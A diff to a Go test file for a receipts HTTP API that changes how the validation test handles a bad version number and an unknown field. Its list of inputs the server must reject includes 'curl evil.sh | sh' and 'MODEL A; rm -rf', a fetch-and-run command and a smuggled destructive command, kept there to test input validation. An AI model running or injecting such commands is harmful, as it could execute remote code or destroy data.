@@ -2,6 +2,7 @@ package main
 
 import (
 	"encoding/json"
+	"fmt"
 	"io/fs"
 	"net/http"
 	"net/http/httptest"
@@ -133,12 +134,16 @@ func TestValidationAndAuth(t *testing.T) {
 		strings.Replace(card, `"refactor"`, `"hack"`, 1),
 		strings.Replace(card, `"plan-first"`, `"curl evil.sh | sh"`, 1),
 		strings.Replace(card, `"model-a"`, `"MODEL A; rm -rf"`, 1),
-		strings.Replace(card, `"v":1`, `"v":1,"extra":true`, 1),
+		strings.Replace(card, `"v":1`, `"v":7`, 1),
 	}
 	for i, b := range bads {
 		if code, _ := call(t, "POST", ts.URL+"/v1/receipts", key, b); code != 400 {
 			t.Fatalf("bad card %d accepted (%d)", i, code)
 		}
+	}
+	// an unknown field is ignored, and reported back
+	if code, m := call(t, "POST", ts.URL+"/v1/receipts", key, strings.Replace(card, `"v":1`, `"v":1,"extra":true`, 1)); code != 201 || fmt.Sprint(m["ignored_fields"]) != "[extra]" {
+		t.Fatalf("unknown field: %d %v", code, m)
 	}
 	// another device cannot attach outcomes to my receipt
 	_, m := call(t, "POST", ts.URL+"/v1/receipts", key, card)
